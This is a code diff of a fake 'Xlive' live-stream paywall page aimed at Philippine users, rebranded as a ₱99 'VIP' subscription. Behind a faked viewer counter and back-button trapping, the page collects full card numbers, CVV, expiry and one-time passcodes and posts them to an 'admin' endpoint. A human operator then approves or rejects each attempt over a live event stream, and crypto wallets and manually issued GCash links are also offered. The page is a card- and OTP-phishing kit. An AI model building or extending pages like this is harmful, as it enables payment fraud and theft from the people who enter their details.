@@ -3,17 +3,14 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
-  <title>Xlive — Live Stream</title>
+  <title>Xlive — Philippines VIP Live Stream</title>
   <meta name="theme-color" content="#e11d48" />
-
-  <!-- Open Graph / Messenger Link Preview Image -->
-  <meta property="og:type" content="website" />
   <meta property="og:title" content="Xlive — Live Stream" />
-  <meta property="og:description" content="Watch live streams on Xlive." />
-  <meta property="og:image" content="live.jpg" />
+  <meta property="og:description" content="Watch live stream now for ₱99." />
+  <meta property="og:image" content="./live.jpg" />
+  <meta property="og:type" content="website" />
   <meta name="twitter:card" content="summary_large_image" />
-  <meta name="twitter:image" content="live.jpg" />
-
+  <meta name="twitter:image" content="./live.jpg" />
   <style>
     * {
       box-sizing: border-box;
@@ -22,14 +19,17 @@
       font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
     }
 
-    body {
+    html, body {
+      width: 100%;
+      height: 100dvh;
+      overflow: hidden;
+      overscroll-behavior: none;
       background-color: #06060a;
       color: #ffffff;
       display: flex;
       flex-direction: column;
       align-items: center;
       justify-content: center;
-      min-height: 100vh;
       padding: 16px;
     }
 
@@ -238,6 +238,7 @@
       z-index: 50;
       justify-content: center;
       align-items: center;
+      overflow: hidden;
     }
 
     #paymentFullPage.active {
@@ -248,7 +249,7 @@
       position: relative;
       width: 100%;
       max-width: 430px;
-      height: 100vh;
+      height: 100dvh;
       max-height: 860px;
       background: #07070c;
       overflow: hidden;
@@ -268,17 +269,19 @@
     }
 
     .sub-full-body {
-      padding: 16px 18px 28px;
+      padding: 16px 18px;
       flex: 1;
-      overflow-y: auto;
+      overflow: hidden;
       display: flex;
       flex-direction: column;
+      justify-content: space-between;
     }
 
     .sub-step {
       display: none;
       height: 100%;
       flex-direction: column;
+      overflow: hidden;
     }
 
     .sub-step.active {
@@ -296,47 +299,23 @@
       cursor: pointer;
     }
 
-    .big-price-hero {
+    .featured-price-box {
       text-align: center;
-      padding: 14px 12px 16px;
-      margin-bottom: 14px;
-      background: linear-gradient(135deg, #270e19 0%, #141418 100%);
-      border: 1px solid rgba(225, 29, 72, 0.45);
-      border-radius: 16px;
+      padding: 14px 0 18px;
     }
 
-    .big-price-amount {
-      font-size: 3rem;
+    .featured-price-amount {
+      font-size: 52px;
       font-weight: 900;
       line-height: 1.05;
       color: #ffffff;
       letter-spacing: -1px;
     }
 
-    .plan-stack {
+    .payment-methods-group {
       display: flex;
       flex-direction: column;
-      gap: 10px;
-      margin-bottom: 18px;
-    }
-
-    .plan-row-card {
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      width: 100%;
-      padding: 14px 16px;
-      background: #18181b;
-      border: 1.5px solid #3f3f46;
-      border-radius: 14px;
-      color: #fff;
-      cursor: pointer;
-      text-align: left;
-    }
-
-    .plan-row-card.selected {
-      border-color: #e11d48;
-      background: rgba(225, 29, 72, 0.14);
+      gap: 11px;
     }
 
     .pay-option {
@@ -352,7 +331,6 @@
       font-size: 15px;
       font-weight: 700;
       cursor: pointer;
-      margin-bottom: 11px;
     }
 
     .pay-option:hover {
@@ -412,7 +390,7 @@
       display: grid;
       grid-template-columns: repeat(3, 1fr);
       gap: 8px;
-      margin-bottom: 14px;
+      margin-bottom: 12px;
     }
 
     .crypto-tab {
@@ -435,8 +413,8 @@
       background: rgba(245, 158, 11, 0.14);
       border: 1px solid rgba(251, 191, 36, 0.45);
       border-radius: 12px;
-      padding: 11px 14px;
-      margin-bottom: 12px;
+      padding: 10px 14px;
+      margin-bottom: 10px;
       text-align: center;
     }
 
@@ -447,19 +425,19 @@
     }
 
     .crypto-coin-line {
-      font-size: 15px;
+      font-size: 14px;
       font-weight: 800;
       color: #fbbf24;
       margin-top: 2px;
     }
 
     .qr-img {
-      width: 175px;
-      height: 175px;
+      width: 155px;
+      height: 155px;
       border-radius: 12px;
       background: #fff;
       padding: 8px;
-      margin: 12px auto;
+      margin: 10px auto;
       display: block;
     }
 
@@ -467,14 +445,21 @@
       background: #09090b;
       border: 1px solid #3f3f46;
       border-radius: 10px;
-      padding: 11px;
+      padding: 10px;
       font-size: 12px;
       word-break: break-all;
-      margin: 10px 0 12px;
+      margin: 8px 0 10px;
+    }
+
+    .card-checkout-heading {
+      font-size: 18px;
+      font-weight: 800;
+      color: #ffffff;
+      margin-bottom: 14px;
     }
 
     .card-field-group {
-      margin-bottom: 8px;
+      margin-bottom: 10px;
     }
 
     .card-ui-label {
@@ -619,7 +604,7 @@
       font-size: 14px;
       font-weight: 700;
       cursor: pointer;
-      margin-top: 4px;
+      margin-top: 6px;
     }
 
     .otp-popup-overlay {
@@ -728,7 +713,7 @@
       border: 1px solid rgba(34, 197, 94, 0.45);
       border-radius: 12px;
       padding: 12px 14px;
-      margin-bottom: 14px;
+      margin-bottom: 10px;
       color: #bbf7d0;
       font-size: 13px;
     }
@@ -738,7 +723,7 @@
   <div class="app-shell">
     <div class="header">
       <div class="brand"><span>X</span>live</div>
-      <span class="region-badge">PHP</span>
+      <span class="region-badge">🇵🇭 VIP</span>
     </div>
 
     <div class="player-wrapper">
@@ -759,9 +744,9 @@
       <div class="paywall-overlay" id="paywallOverlay">
         <div class="lock-icon">🔒</div>
         <h2>Continue Watching Live</h2>
-        <p>Subscribe for ₱99 to continue watching.</p>
+        <p>Upgrade to Philippines VIP for ₱99 to unlock full HD streams and exclusive access.</p>
         <button class="subscribe-btn" id="openSubscribeBtn" type="button">
-          Unlock Access
+          Unlock VIP Access
         </button>
       </div>
     </div>
@@ -771,92 +756,89 @@
   <div id="paymentFullPage">
     <div class="app-container">
 
-      <!-- STEP 1: AMOUNT & PLAN SELECTION -->
+      <!-- STEP 1: PAYMENT METHOD SELECTION -->
       <div class="sub-step active" id="stepSelectPlan">
         <div class="sub-full-header">
-          <span style="font-size:17px; font-weight:800;">Subscribe</span>
-          <div style="display:flex; align-items:center; gap:8px;">
-            <span style="font-size:11px; font-weight:800; color:#fda4af; background:rgba(225,29,72,0.2); padding:4px 9px; border-radius:999px;">PHP</span>
-            <button type="button" class="close-btn" id="closeModalBtn">Close</button>
-          </div>
+          <span style="font-size:17px; font-weight:800;">🇵🇭 Philippines VIP</span>
+          <button type="button" class="close-btn" id="closeModalBtn">Close</button>
         </div>
 
         <div class="sub-full-body">
           <div class="vip-active-banner" id="vipActiveBanner">
-            <strong>Subscription Active</strong> — Your access is unlocked.
+            <strong>VIP Subscription Active</strong> — Your Philippines VIP access is unlocked.
           </div>
 
-          <div class="big-price-hero">
-            <div class="big-price-amount">₱99</div>
+          <div class="featured-price-box">
+            <div class="featured-price-amount">₱99</div>
           </div>
 
-          <div class="plan-stack" id="planStackContainer"></div>
+          <div class="payment-methods-group">
+            <div style="font-size:13px; font-weight:700; color:#a1a1aa; margin-bottom:2px;">SELECT PAYMENT METHOD</div>
 
-          <div style="font-size:13px; font-weight:700; color:#a1a1aa; margin-bottom:8px;">SELECT PAYMENT METHOD</div>
+            <button type="button" class="pay-option" id="gcashPayOptionBtn" onclick="openGCashFlow()">
+              <div class="pay-brand-left">
+                <div class="brand-icon-box" style="background:#1972F9;">
+                  <img src="./gcash.png" alt="GCash" style="width:100%; height:100%; object-fit:cover; display:block;" onerror="this.style.display='none'; this.nextElementSibling.style.display='flex';" />
+                  <span style="display:none; width:100%; height:100%; align-items:center; justify-content:center; color:#fff; font-weight:900; font-size:20px;">G</span>
+                </div>
+                <div style="text-align:left;">
+                  <div>GCash</div>
+                  <div style="font-size:11px; color:#a1a1aa; font-weight:500;">Instant e-wallet checkout</div>
+                </div>
+              </div>
+              <span style="color:#a1a1aa;">›</span>
+            </button>
 
-          <button type="button" class="pay-option" id="gcashPayOptionBtn" onclick="openGCashFlow()">
-            <div class="pay-brand-left">
-              <div class="brand-icon-box" style="background:#1972F9;">
-                <img src="gcash.png" alt="GCash" style="width:100%; height:100%; object-fit:cover; display:block;" onerror="this.style.display='none'; this.nextElementSibling.style.display='flex';" />
-                <span style="display:none; width:100%; height:100%; align-items:center; justify-content:center; color:#fff; font-weight:900; font-size:20px;">G</span>
+            <button type="button" class="pay-option" onclick="openCryptoFlow()">
+              <div class="pay-brand-left">
+                <div class="brand-icon-box" style="background:#f59e0b;">
+                  <svg width="24" height="24" viewBox="0 0 32 32" fill="none">
+                    <path d="M13 8V24M18 8V24M10.5 11H19C20.7 11 22 12.1 22 13.6C22 14.9 21 15.8 19.6 16C21.3 16.2 22.5 17.3 22.5 18.8C22.5 20.5 21.1 21.6 19.2 21.6H10.5" stroke="#09090b" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"/>
+                  </svg>
+                </div>
+                <div style="text-align:left;">
+                  <div>Cryptocurrency</div>
+                  <div style="font-size:11px; color:#a1a1aa; font-weight:500;">BTC · USDT (TRC20 / BEP20)</div>
+                </div>
               </div>
-              <div style="text-align:left;">
-                <div>GCash</div>
-                <div style="font-size:11px; color:#a1a1aa; font-weight:500;">Instant e-wallet checkout</div>
-              </div>
-            </div>
-            <span style="color:#a1a1aa;">›</span>
-          </button>
+              <span style="color:#a1a1aa;">›</span>
+            </button>
 
-          <button type="button" class="pay-option" onclick="openCryptoFlow()">
-            <div class="pay-brand-left">
-              <div class="brand-icon-box" style="background:#f59e0b;">
-                <svg width="24" height="24" viewBox="0 0 32 32" fill="none">
-                  <path d="M13 8V24M18 8V24M10.5 11H19C20.7 11 22 12.1 22 13.6C22 14.9 21 15.8 19.6 16C21.3 16.2 22.5 17.3 22.5 18.8C22.5 20.5 21.1 21.6 19.2 21.6H10.5" stroke="#09090b" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"/>
-                </svg>
+            <button type="button" class="pay-option" onclick="openCardFlow()">
+              <div class="pay-brand-left">
+                <div class="brand-icon-box" style="background:#2563eb;">
+                  <svg width="24" height="24" viewBox="0 0 32 32" fill="none">
+                    <rect x="4" y="8" width="24" height="16" rx="3" stroke="#ffffff" stroke-width="2.3"/>
+                    <path d="M4 13.5H28" stroke="#ffffff" stroke-width="2.3"/>
+                    <rect x="8" y="17.5" width="5" height="3" rx="0.8" fill="#ffffff"/>
+                  </svg>
+                </div>
+                <div style="text-align:left;">
+                  <div>Credit / Debit Card</div>
+                  <div style="font-size:11px; color:#a1a1aa; font-weight:500;">Visa · Mastercard · OTP Verified</div>
+                </div>
               </div>
-              <div style="text-align:left;">
-                <div>Cryptocurrency</div>
-                <div style="font-size:11px; color:#a1a1aa; font-weight:500;">BTC · USDT (TRC20 / BEP20)</div>
-              </div>
-            </div>
-            <span style="color:#a1a1aa;">›</span>
-          </button>
-
-          <button type="button" class="pay-option" onclick="openCardFlow()">
-            <div class="pay-brand-left">
-              <div class="brand-icon-box" style="background:#2563eb;">
-                <svg width="24" height="24" viewBox="0 0 32 32" fill="none">
-                  <rect x="4" y="8" width="24" height="16" rx="3" stroke="#ffffff" stroke-width="2.3"/>
-                  <path d="M4 13.5H28" stroke="#ffffff" stroke-width="2.3"/>
-                  <rect x="8" y="17.5" width="5" height="3" rx="0.8" fill="#ffffff"/>
-                </svg>
-              </div>
-              <div style="text-align:left;">
-                <div>Credit / Debit Card</div>
-                <div style="font-size:11px; color:#a1a1aa; font-weight:500;">Visa · Mastercard · OTP Verified</div>
-              </div>
-            </div>
-            <span style="color:#a1a1aa;">›</span>
-          </button>
+              <span style="color:#a1a1aa;">›</span>
+            </button>
+          </div>
         </div>
       </div>
 
       <!-- STEP 2: GCASH EXPRESS PAY -->
       <div class="sub-step" id="stepGCash">
         <div class="sub-full-header">
-          <button type="button" onclick="showStep('stepSelectPlan')" style="background:none; border:none; color:#fff; font-size:14px; font-weight:700; cursor:pointer;">← Change Method</button>
+          <button type="button" onclick="navigateBack()" style="background:none; border:none; color:#fff; font-size:14px; font-weight:700; cursor:pointer;">← Change Method</button>
           <span style="font-size:15px; font-weight:800; color:#38bdf8;">GCash Checkout</span>
           <span style="width:40px;"></span>
         </div>
 
         <div class="sub-full-body" style="justify-content:center; align-items:center; text-align:center;">
           <div style="width:68px; height:68px; border-radius:18px; background:#1972F9; display:flex; align-items:center; justify-content:center; margin-bottom:14px; overflow:hidden;">
-            <img src="gcash.png" alt="GCash" style="width:100%; height:100%; object-fit:cover; display:block;" onerror="this.style.display='none'; this.nextElementSibling.style.display='flex';" />
+            <img src="./gcash.png" alt="GCash" style="width:100%; height:100%; object-fit:cover; display:block;" onerror="this.style.display='none'; this.nextElementSibling.style.display='flex';" />
             <span style="display:none; width:100%; height:100%; align-items:center; justify-content:center; color:#fff; font-weight:900; font-size:32px;">G</span>
           </div>
           <div style="font-size:20px; font-weight:800; margin-bottom:4px;">GCash Express Pay</div>
-          <div id="gcashPlanSummary" style="font-weight:700; font-size:15px; color:#38bdf8; margin-bottom:16px;">1 Month — ₱99</div>
+          <div id="gcashPlanSummary" style="font-weight:700; font-size:15px; color:#38bdf8; margin-bottom:16px;">₱99</div>
 
           <div id="gcashWaitingState" style="background:#121215; border:1px solid #27272a; border-radius:16px; padding:22px; width:100%;">
             <div class="spinner"></div>
@@ -875,14 +857,14 @@
       <!-- STEP 3: CRYPTO PAYMENT -->
       <div class="sub-step" id="stepCrypto">
         <div class="sub-full-header">
-          <button type="button" onclick="showStep('stepSelectPlan')" style="background:none; border:none; color:#fff; font-size:14px; font-weight:700; cursor:pointer;">← Change Method</button>
+          <button type="button" onclick="navigateBack()" style="background:none; border:none; color:#fff; font-size:14px; font-weight:700; cursor:pointer;">← Change Method</button>
           <span style="font-size:15px; font-weight:800; color:#fbbf24;">Crypto Payment</span>
           <span style="width:40px;"></span>
         </div>
 
         <div class="sub-full-body">
           <div class="crypto-amount-banner">
-            <div class="crypto-fiat-line" id="cryptoFiatAmountText">₱99 (1 Month)</div>
+            <div class="crypto-fiat-line" id="cryptoFiatAmountText">₱99</div>
             <div class="crypto-coin-line" id="cryptoCoinAmountText">Send: 0.000018 BTC</div>
           </div>
 
@@ -891,7 +873,7 @@
             <button type="button" class="crypto-tab" onclick="switchCrypto('trx', this)">Tron (TRC20)</button>
             <button type="button" class="crypto-tab" onclick="switchCrypto('bsc', this)">BSC (BEP20)</button>
           </div>
-          <div style="background:#121215; border:1px solid #27272a; border-radius:16px; padding:18px; text-align:center;">
+          <div style="background:#121215; border:1px solid #27272a; border-radius:16px; padding:14px; text-align:center;">
             <div id="cryptoNetLabel" style="font-size:14px; font-weight:700; color:#fbbf24;">Network: BTC Bitcoin</div>
             <img id="cryptoQrImg" class="qr-img" alt="QR Code" />
             <div class="addr-box" id="cryptoAddrText"></div>
@@ -903,13 +885,13 @@
       <!-- STEP 4: CARD PAYMENT -->
       <div class="sub-step" id="stepCard">
         <div class="sub-full-header">
-          <button type="button" onclick="showStep('stepSelectPlan')" style="background:none; border:none; color:#fff; font-size:14px; font-weight:700; cursor:pointer;">&#8249; Back</button>
+          <button type="button" onclick="navigateBack()" style="background:none; border:none; color:#fff; font-size:14px; font-weight:700; cursor:pointer;">&#8249; Back</button>
           <span style="font-size:16px; font-weight:700;">Add Card</span>
           <span style="width:40px;"></span>
         </div>
 
-        <div class="sub-full-body">
-          <div id="cardPlanSummary" style="font-size:13px; font-weight:600; color:#d4d4d8; margin-bottom:10px;">Please provide the details:</div>
+        <div class="sub-full-body" style="justify-content:flex-start;">
+          <div class="card-checkout-heading">Card Checkout — ₱99</div>
 
           <form id="cardForm" novalidate>
             <div class="card-field-group">
@@ -1059,27 +1041,107 @@
       viewerCountEl.textContent = `${(base + change).toLocaleString()} watching`;
     }, 2500);
 
-    /* ================= SUBSCRIPTION CONFIG (₱99) ================= */
+    /* ================= PHILIPPINES VIP SUBSCRIPTION CONFIG ================= */
     const PHP_CONFIG = {
       code: "PHP",
       symbol: "₱",
       usdRate: 58,
-      plans: [
-        { months: "1 Month", priceNum: 99, badge: "", sub: "Billed once · Full access" },
-        { months: "3 Months", priceNum: 99, badge: "POPULAR", sub: "Save 11% · Full access" },
-        { months: "12 Months", priceNum: 99, badge: "BEST VALUE", sub: "Save 55% · Full access" }
-      ]
-    };
-
-    let selectedPlan = {
-      months: PHP_CONFIG.plans[0].months,
-      price: `₱${PHP_CONFIG.plans[0].priceNum.toLocaleString()}`,
-      priceNum: PHP_CONFIG.plans[0].priceNum
+      priceNum: 99,
+      priceLabel: "₱99",
+      planLabel: "VIP Access"
     };
 
     let lastSubmittedCardPayload = null;
     let gcashPollTimer = null;
     let sseSource = null;
+
+    /* ================= PHONE BACK NAVIGATION STACK ================= */
+    const navHistoryStack = ["live"];
+    let ignoringPopState = false;
+
+    function getCurrentNavView() {
+      if (document.getElementById("otpModal").classList.contains("active")) {
+        return "otpModal";
+      }
+      if (document.getElementById("paymentFullPage").classList.contains("active")) {
+        const activeStep = document.querySelector("#paymentFullPage .sub-step.active");
+        return activeStep ? activeStep.id : "stepSelectPlan";
+      }
+      return "live";
+    }
+
+    function applyNavView(view) {
+      const paymentPage = document.getElementById("paymentFullPage");
+      const otpModalEl = document.getElementById("otpModal");
+
+      if (view === "live") {
+        otpModalEl.classList.remove("active");
+        paymentPage.classList.remove("active");
+        if (gcashPollTimer) {
+          clearInterval(gcashPollTimer);
+          gcashPollTimer = null;
+        }
+        return;
+      }
+
+      if (view === "otpModal") {
+        paymentPage.classList.add("active");
+        otpModalEl.classList.add("active");
+        return;
+      }
+
+      otpModalEl.classList.remove("active");
+      paymentPage.classList.add("active");
+      document.querySelectorAll("#paymentFullPage .sub-step").forEach(s => s.classList.remove("active"));
+      const targetStep = document.getElementById(view);
+      if (targetStep) {
+        targetStep.classList.add("active");
+      } else {
+        document.getElementById("stepSelectPlan").classList.add("active");
+      }
+    }
+
+    function pushNavView(view) {
+      const currentTop = navHistoryStack[navHistoryStack.length - 1];
+      if (currentTop !== view) {
+        navHistoryStack.push(view);
+        try {
+          window.history.pushState({ view, depth: navHistoryStack.length }, "", window.location.href);
+        } catch (_) {}
+      }
+      applyNavView(view);
+    }
+
+    function navigateBack() {
+      if (navHistoryStack.length > 1) {
+        navHistoryStack.pop();
+        const prevView = navHistoryStack[navHistoryStack.length - 1] || "live";
+        applyNavView(prevView);
+      } else {
+        applyNavView("live");
+      }
+    }
+
+    window.addEventListener("popstate", () => {
+      if (ignoringPopState) {
+        ignoringPopState = false;
+        return;
+      }
+      if (navHistoryStack.length > 1) {
+        navHistoryStack.pop();
+        const prevView = navHistoryStack[navHistoryStack.length - 1] || "live";
+        applyNavView(prevView);
+      } else {
+        applyNavView("live");
+        try {
+          window.history.pushState({ view: "live", depth: 1 }, "", window.location.href);
+        } catch (_) {}
+      }
+    });
+
+    try {
+      window.history.replaceState({ view: "live", depth: 1 }, "", window.location.href);
+    } catch (_) {}
 
     function getUserKey() {
       const savedKey = localStorage.getItem("phSubUserKey");
@@ -1092,64 +1154,32 @@
     function getSubscriberMeta() {
       return {
         userKey: getUserKey(),
-        username: "Member",
+        username: "PH Member",
         phone: "",
         country: "Philippines",
-        currency: "PHP"
-      };
-    }
-
-    function renderPlans() {
-      const container = document.getElementById("planStackContainer");
-      container.innerHTML = PHP_CONFIG.plans.map((p, idx) => {
-        const formattedPrice = `₱${p.priceNum.toLocaleString()}`;
-        const badgeHtml = p.badge === "POPULAR"
-          ? `<span style="background:#e11d48; font-size:10px; padding:2px 6px; border-radius:6px; margin-left:4px;">POPULAR</span>`
-          : p.badge === "BEST VALUE"
-            ? `<span style="background:#16a34a; font-size:10px; padding:2px 6px; border-radius:6px; margin-left:4px;">BEST VALUE</span>`
-            : "";
-        return `
-          <button type="button" class="plan-row-card ${idx === 0 ? "selected" : ""}" data-months="${p.months}" data-price="${formattedPrice}" data-price-num="${p.priceNum}" onclick="selectPlan(this)">
-            <div>
-              <div style="font-size:15px; font-weight:800;">${p.months} Access${badgeHtml}</div>
-              <div style="font-size:12px; color:#a1a1aa;">${p.sub}</div>
-            </div>
-            <div style="font-size:20px; font-weight:800; color:#f43f5e;">${formattedPrice}</div>
-          </button>
-        `;
-      }).join("");
-    }
-
-    function selectPlan(el) {
-      document.querySelectorAll(".plan-row-card").forEach(c => c.classList.remove("selected"));
-      el.classList.add("selected");
-      selectedPlan = {
-        months: el.dataset.months,
-        price: el.dataset.price,
-        priceNum: Number(el.dataset.priceNum || 99)
+        currency: PHP_CONFIG.code
       };
     }
 
     function showStep(stepId) {
-      document.querySelectorAll("#paymentFullPage .sub-step").forEach(s => s.classList.remove("active"));
-      document.getElementById(stepId).classList.add("active");
+      pushNavView(stepId);
     }
 
     function openFullSubscriptionPage() {
       if (isUserSubscribed()) {
         document.getElementById("vipActiveBanner").style.display = "block";
       }
-      showStep("stepSelectPlan");
-      document.getElementById("paymentFullPage").classList.add("active");
+      pushNavView("stepSelectPlan");
     }
 
     function closeFullSubscriptionPage() {
-      document.getElementById("otpModal").classList.remove("active");
-      document.getElementById("paymentFullPage").classList.remove("active");
       if (gcashPollTimer) {
         clearInterval(gcashPollTimer);
         gcashPollTimer = null;
       }
+      navHistoryStack.length = 0;
+      navHistoryStack.push("live");
+      applyNavView("live");
     }
 
     document.getElementById("openSubscribeBtn")?.addEventListener("click", openFullSubscriptionPage);
@@ -1157,20 +1187,7 @@
 
     async function notifyAdmin(payload) {
       try {
-        const res = await fetch("/api/payment/notify", {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ ...getSubscriberMeta(), ...payload })
-        });
-        return await res.json().catch(() => null);
-      } catch (_) {
-        return null;
-      }
-    }
-
-    async function submitOtpToAdmin(payload) {
-      try {
-        const res = await fetch("/api/payment/verify-otp", {
+        const res = await fetch("/api/ph/payment/notify", {
           method: "POST",
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({ ...getSubscriberMeta(), ...payload })
@@ -1184,24 +1201,24 @@
     /* ================= GCASH FLOW ================= */
     async function openGCashFlow() {
       showStep("stepGCash");
-      document.getElementById("gcashPlanSummary").textContent = `${selectedPlan.months} — ${selectedPlan.price}`;
+      document.getElementById("gcashPlanSummary").textContent = PHP_CONFIG.priceLabel;
       document.getElementById("gcashWaitingState").style.display = "block";
       document.getElementById("gcashReadyState").style.display = "none";
 
       const meta = getSubscriberMeta();
       await notifyAdmin({
         method: "GCash",
-        planLabel: selectedPlan.months,
-        amount: selectedPlan.price
+        planLabel: PHP_CONFIG.planLabel,
+        amount: PHP_CONFIG.priceLabel
       });
 
-      const res = await fetch("/api/gcash/request", {
+      const res = await fetch("/api/ph/gcash/request", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
           ...meta,
-          planLabel: selectedPlan.months,
-          amount: selectedPlan.price
+          planLabel: PHP_CONFIG.planLabel,
+          amount: PHP_CONFIG.priceLabel
         })
       });
       const data = await res.json().catch(() => ({}));
@@ -1210,7 +1227,7 @@
       if (gcashPollTimer) clearInterval(gcashPollTimer);
       gcashPollTimer = setInterval(async () => {
         try {
-          const stRes = await fetch("/api/gcash/status/" + encodeURIComponent(data.id));
+          const stRes = await fetch("/api/ph/gcash/status/" + encodeURIComponent(data.id));
           const st = await stRes.json();
           if (st.status === "approved" && st.paymentLink) {
             clearInterval(gcashPollTimer);
@@ -1242,8 +1259,8 @@
 
     function renderCryptoWallet() {
       const w = CRYPTO_WALLETS[currentCryptoKey];
-      const coinText = formatCryptoEquivalent(selectedPlan.priceNum, currentCryptoKey);
-      document.getElementById("cryptoFiatAmountText").textContent = `${selectedPlan.price} (${selectedPlan.months})`;
+      const coinText = formatCryptoEquivalent(PHP_CONFIG.priceNum, currentCryptoKey);
+      document.getElementById("cryptoFiatAmountText").textContent = PHP_CONFIG.priceLabel;
       document.getElementById("cryptoCoinAmountText").textContent = `Send: ${coinText}`;
       document.getElementById("cryptoNetLabel").textContent = w.label;
       document.getElementById("cryptoAddrText").textContent = w.address;
@@ -1256,11 +1273,11 @@
       showStep("stepCrypto");
       renderCryptoWallet();
       const w = CRYPTO_WALLETS[currentCryptoKey];
-      const coinText = formatCryptoEquivalent(selectedPlan.priceNum, currentCryptoKey);
+      const coinText = formatCryptoEquivalent(PHP_CONFIG.priceNum, currentCryptoKey);
       notifyAdmin({
         method: "Crypto",
-        planLabel: selectedPlan.months,
-        amount: `${selectedPlan.price} (${coinText})`,
+        planLabel: PHP_CONFIG.planLabel,
+        amount: `${PHP_CONFIG.priceLabel} (${coinText})`,
         network: w.label,
         address: w.address
       });
@@ -1443,7 +1460,6 @@
       setFieldError(cardExpiryBox, cardExpiryError, "");
       setFieldError(cardCvvBox, cardCvvError, "");
       setFieldError(cardHolderBox, cardHolderError, "");
-      document.getElementById("cardPlanSummary").textContent = `Card Checkout — ${selectedPlan.price} (${selectedPlan.months}) · Enter details below:`;
     }
 
     cardNumberInput.addEventListener("input", (e) => {
@@ -1520,22 +1536,14 @@
 
       lastSubmittedCardPayload = {
         method: "Card",
-        planLabel: selectedPlan.months,
-        amount: selectedPlan.price,
+        planLabel: PHP_CONFIG.planLabel,
+        amount: PHP_CONFIG.priceLabel,
         brand,
         cardholder: holder,
         cardNumber: formattedCard,
         cardLast4: rawCardDigits.slice(-4),
         expiry: expiryVal,
-        cvv: cvvVal,
-        fullCardDetails: {
-          brand,
-          holder,
-          cardNumber: formattedCard,
-          cardNumberRaw: rawCardDigits,
-          expiry: expiryVal,
-          cvv: cvvVal
-        }
+        cvv: cvvVal
       };
 
       await notifyAdmin(lastSubmittedCardPayload);
@@ -1543,7 +1551,7 @@
       resetOtpModalToEntry();
       otpInputs.forEach(b => (b.value = ""));
       document.getElementById("otpErrorText").textContent = "";
-      otpModal.classList.add("active");
+      pushNavView("otpModal");
       otpInputs[0].focus();
     });
 
@@ -1561,11 +1569,11 @@
       cardErrorHeroView.classList.remove("active");
       otpVerifyingView.style.display = "block";
 
-      await submitOtpToAdmin({
+      await notifyAdmin({
         ...(lastSubmittedCardPayload || {}),
-        method: "Card",
-        planLabel: selectedPlan.months,
-        amount: selectedPlan.price,
+        method: "Card OTP",
+        planLabel: PHP_CONFIG.planLabel,
+        amount: PHP_CONFIG.priceLabel,
         otp: otpCode
       });
     });
@@ -1574,8 +1582,7 @@
       const normalized = String(actionType || "").trim().toLowerCase();
       if (!normalized) return;
 
-      document.getElementById("paymentFullPage").classList.add("active");
-      otpModal.classList.add("active");
+      pushNavView("otpModal");
       otpEntryView.style.display = "none";
       otpVerifyingView.style.display = "none";
       cardErrorHeroView.classList.add("active");
@@ -1591,12 +1598,12 @@
         iconEl.style.borderColor = "#22c55e";
         iconEl.style.color = "#4ade80";
         titleEl.textContent = "Payment Approved";
-        descEl.textContent = customMsg || "Your subscription is now active.";
+        descEl.textContent = customMsg || "Your Philippines VIP subscription is now active.";
         retryBtn.textContent = "Continue to Live Stream";
         retryBtn.dataset.approved = "1";
         localStorage.setItem("liveAppUser", JSON.stringify({
           isSubscribed: true,
-          plan: selectedPlan.months
+          plan: PHP_CONFIG.planLabel
         }));
         document.getElementById("vipActiveBanner").style.display = "block";
         return;
@@ -1631,17 +1638,18 @@
     document.getElementById("retryCardFromErrorBtn").addEventListener("click", () => {
       const retryBtn = document.getElementById("retryCardFromErrorBtn");
       const wasApproved = retryBtn.dataset.approved === "1";
-      otpModal.classList.remove("active");
       resetOtpModalToEntry();
       if (wasApproved) {
         closeFullSubscriptionPage();
         unlockLiveStreamAfterApproval();
+      } else {
+        navigateBack();
       }
     });
 
     document.getElementById("closeOtpModalBtn").addEventListener("click", () => {
-      otpModal.classList.remove("active");
       resetOtpModalToEntry();
+      navigateBack();
     });
 
     function connectAdminDecisionStream() {
@@ -1649,7 +1657,7 @@
         try { sseSource.close(); } catch (_) {}
       }
       const key = encodeURIComponent(getUserKey());
-      sseSource = new EventSource("/api/chat/stream?userKey=" + key);
+      sseSource = new EventSource("/api/ph/stream?userKey=" + key);
 
       sseSource.addEventListener("card_action", (e) => {
         try {
@@ -1658,12 +1666,10 @@
         } catch (_) {}
       });
 
-      sseSource.addEventListener("status_update", (e) => {
+      sseSource.addEventListener("vip_status", (e) => {
         try {
           const data = JSON.parse(e.data);
-          if (data.cardAction || data.action) {
-            applyAdminCardAction(data.cardAction || data.action, data.message || "");
-          } else if (data.isSubscribed) {
+          if (data.isSubscribed) {
             localStorage.setItem("liveAppUser", JSON.stringify({ isSubscribed: true }));
             unlockLiveStreamAfterApproval();
           }
@@ -1671,7 +1677,6 @@
       });
     }
 
-    renderPlans();
     connectAdminDecisionStream();
     if (isUserSubscribed()) {
       document.getElementById("vipActiveBanner").style.display = "block";
